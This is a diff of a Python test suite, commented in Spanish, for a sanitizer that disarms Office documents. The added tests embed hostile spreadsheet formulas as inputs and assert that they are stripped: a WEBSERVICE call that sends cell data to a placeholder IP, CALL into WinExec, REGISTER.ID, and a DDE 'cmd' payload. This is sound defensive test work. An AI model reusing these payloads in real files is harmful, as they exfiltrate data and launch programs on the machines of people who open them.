@@ -236,8 +236,8 @@ hoja_macros = empaquetar([("[Content_Types].xml", tipos("application/vnd.openxml
                                                         b'<row r="2"><c r="A2"><f>HALT()</f></c></row></sheetData></xm:macrosheet>')])
 sin_xlm, _, motivo_xlm = documentos.desarmar(hoja_macros, "x.xlsx")
 assert abrir(sin_xlm)["xl/macrosheets/sheet1.xml"] == b'<xm:macrosheet xmlns="m" xmlns:xm="x"><sheetData/></xm:macrosheet>', motivo_xlm
-assert motivo_xlm == "macros de Excel 4.0 vaciadas (xl/macrosheets/sheet1.xml); " + documentos.SIN_MIRAR, motivo_xlm
-assert documentos.desarmar(sin_xlm, "x.xlsx") == (None, "x.xlsx", "documento de Office sin macros; " + documentos.SIN_MIRAR), "vaciada, ya no se cuenta"
+assert motivo_xlm == "macros de Excel 4.0 vaciadas (xl/macrosheets/sheet1.xml)", motivo_xlm
+assert documentos.desarmar(sin_xlm, "x.xlsx") == (None, "x.xlsx", "documento de Office sin nada activo"), "vaciada, ya no se cuenta"
 # ...en un .xlsb la hoja de macros es binaria: se queda y se cuenta
 hoja_bin = empaquetar([("[Content_Types].xml", tipos("application/vnd.ms-excel.sheet.binary.macroEnabled.main", parte="/xl/workbook.bin")),
                        ("_rels/.rels", rels(("rId1", R + "officeDocument", "xl/workbook.bin"))), ("xl/workbook.bin", b"libro"),
@@ -274,6 +274,22 @@ assert b"cmd|" not in dentro_x["xl/worksheets/sheet1.xml"] and b"<v>0</v>" in de
 assert b'ddeService="remany-quitado"' in dentro_x["xl/externalLinks/externalLink1.xml"], dentro_x
 assert motivo_dde_x.startswith("campos DDE desactivados (xl/externallinks/externallink1.xml, xl/worksheets/sheet1.xml)"), motivo_dde_x
 assert documentos.desarmar(sin_dde_x, "x.xlsx")[0] is None
+# 2026-11-23: fórmulas que, sin DDE, arrancan algo o van a la red al calcularse (RTD, WEBSERVICE, IMAGE, CALL, REGISTER; también con «_xlfn.» y en minúsculas):
+# fuera la fórmula y se queda el valor, en la misma hoja que una DDE; una función normal que acaba igual (MICALL) o el nombre en una cadena se quedan
+activas = (b'<worksheet xmlns="m"><sheetData><row r="1"><c r="A1"><f>RTD("malo.servidor",,"x")</f><v>1</v></c>'
+           b'<c r="B1"><f>_xlfn.WEBSERVICE("http://203.0.113.9/?"&amp;A2)</f><v>ok</v></c><c r="C1"><f>call("kernel32","WinExec","JCJ","calc",0)</f><v>2</v></c>'
+           b'<c r="D1"><f>REGISTER.ID("x.dll","y")</f><v>3</v></c><c r="E1"><f>_xlfn.IMAGE("http://203.0.113.9/p.png")</f><v>4</v></c>'
+           b'<c r="F1"><f>MICALL(A1)</f><v>5</v></c><c r="G1"><f>CONCAT("RTD(",A1)</f><v>6</v></c><c r="H1"><f>cmd|\'/c calc\'!A0</f><v>7</v></c></row></sheetData></worksheet>')
+libro_activo = empaquetar([("[Content_Types].xml", tipos(XLSX, parte="/xl/workbook.xml")), ("_rels/.rels", rels(("rId1", R + "officeDocument", "xl/workbook.xml"))),
+                           ("xl/workbook.xml", b"<x/>"), ("xl/worksheets/sheet1.xml", activas)])
+sin_activas, _, motivo_activas = documentos.desarmar(libro_activo, "x.xlsx")
+hoja_sin = abrir(sin_activas)["xl/worksheets/sheet1.xml"]
+for fuera in (b"RTD(\"malo", b"WEBSERVICE", b"call(", b"REGISTER", b"IMAGE", b"cmd|"):
+    assert fuera not in hoja_sin, (fuera, hoja_sin)
+assert all(f"<v>{n}</v>".encode() in hoja_sin for n in (1, "ok", 2, 3, 4, 5, 6, 7)) and b"<f>MICALL(A1)</f>" in hoja_sin and b'CONCAT("RTD(",A1)' in hoja_sin, hoja_sin
+assert motivo_activas == ("campos DDE desactivados (xl/worksheets/sheet1.xml); fórmulas que arrancan un programa o van a la red quitadas, con su último valor "
+                          "(xl/worksheets/sheet1.xml)"), motivo_activas
+assert documentos.desarmar(sin_activas, "x.xlsx") == (None, "x.xlsx", "documento de Office sin nada activo")
 # Acciones de PowerPoint que lanzan un programa: pasan a noaction y su destino se desvía; un enlace normal se queda
 PPTX = "application/vnd.openxmlformats-officedocument.presentationml.presentation.main+xml"
 diapositiva = (b'<p:sld xmlns:p="p" xmlns:a="a" xmlns:r="r"><a:hlinkClick r:id="rId1" action="ppaction://program"/>'
